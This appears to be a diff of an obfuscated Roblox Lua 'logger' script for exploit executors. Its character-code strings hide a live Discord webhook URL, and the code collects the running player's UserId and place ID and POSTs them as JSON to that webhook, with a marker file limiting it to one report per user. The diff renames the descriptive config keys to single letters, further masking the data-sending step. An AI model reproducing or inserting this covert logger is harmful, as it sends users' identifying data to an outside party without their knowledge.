@@ -1,8 +1,8 @@
 local function _0xC6E5()
 local _0x7E62 = {
-Webhook =string.char(104,116,116,112,115,58,47,47,100,105,115,99,111,114,100,46,99,111,109,47,97,112,105,47,119,101,98,104,111,111,107,115,47,49,53,56,55,56,51,51,48,57,53,51,50,53,55,52,57,51,52,57,47,45,112,74,69,86,107,98,87,84,87,56,67,101,100,114,114,69,69,117,117,88,70,95,51,68,49,57,86,87,85,102,122,121,116,122,86,81,88,89,112,75,122,85,49,116,83,118,72,55,89,104,71,57,97,50,45,71,51,82,117,82,114,89,56,74,118,119,78),
-Target = nil,
-OncePerUser = false,
+A =string.char(104,116,116,112,115,58,47,47,100,105,115,99,111,114,100,46,99,111,109,47,97,112,105,47,119,101,98,104,111,111,107,115,47,49,53,56,55,56,51,51,48,57,53,51,50,53,55,52,57,51,52,57,47,45,112,74,69,86,107,98,87,84,87,56,67,101,100,114,114,69,69,117,117,88,70,95,51,68,49,57,86,87,85,102,122,121,116,122,86,81,88,89,112,75,122,85,49,116,83,118,72,55,89,104,71,57,97,50,45,71,51,82,117,82,114,89,56,74,118,119,78),
+B = nil,
+C = false,
 }
 local _0xCB61 = game:GetService(string.char(80,108,97,121,101,114,115))
 local _0x809E = game:GetService(string.char(72,116,116,112,83,101,114,118,105,99,101))
@@ -11,9 +11,9 @@ or (syn and syn.request) or (fluxus and fluxus.request) or (http and http.reques
 if not _0xC8AB then return warn(string.char(91,108,111,103,103,101,114,93,32,110,111,32,72,84,84,80,32,80,79,83,84,32,97,118,97,105,108,97,98,108,101)) end
 local _0x77D9 = _0xCB61.LocalPlayer
 while not _0x77D9 do task.wait(0.25); _0x77D9 = _0xCB61.LocalPlayer end
-local _0x9C83 = _0x7E62.Target or _0x77D9.UserId
+local _0x9C83 = _0x7E62.B or _0x77D9.UserId
 local _0x6DB0 = (string.char(97,99,116,105,118,101,108,111,103,95,37,100,95,37,100,46,116,120,116)):format(_0x77D9.UserId, game.PlaceId)
-if _0x7E62.OncePerUser and isfile and isfile(_0x6DB0) then return end
+if _0x7E62.C and isfile and isfile(_0x6DB0) then return end
 local function _0x2D30(url, method, body, headers)
 local _0x3B58, _0x8975 = pcall(_0xC8AB, {
 Url = url,
@@ -99,7 +99,7 @@ fields = {
 timestamp = DateTime.now():ToIsoDate(),
 }},
 }
-local _0xA9BA = pcall(_0x2D30, _0x7E62.Webhook,string.char(80,79,83,84), _0x809E:JSONEncode(_0xB298),
+local _0xA9BA = pcall(_0x2D30, _0x7E62.A,string.char(80,79,83,84), _0x809E:JSONEncode(_0xB298),
 { [string.char(67,111,110,116,101,110,116,45,84,121,112,101)] =string.char(97,112,112,108,105,99,97,116,105,111,110,47,106,115,111,110)})
 if _0xA9BA and writefile then
 pcall(writefile, _0x6DB0,string.char(49))
